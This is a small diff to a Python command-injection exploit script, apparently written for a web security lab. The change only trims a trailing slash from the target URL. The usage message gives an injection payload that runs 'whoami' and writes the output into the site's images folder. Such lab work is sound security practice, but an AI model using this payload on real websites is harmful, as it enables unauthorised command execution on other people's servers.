@@ -26,7 +26,7 @@ if __name__ == "__main__":
 	if len(sys.argv) != 3:
 		print(f"[-] Usage python3 {sys.argv} https://vulnerable_website.com  whoami>/var/www/images/file.txt \\#")
 		sys.exit(-1)
-	url=sys.argv[1]
+	url=sys.argv[1].rstrip("/")
 	inj=sys.argv[2]
 	s=requests.Session()
 	command_injection(s,url,inj)
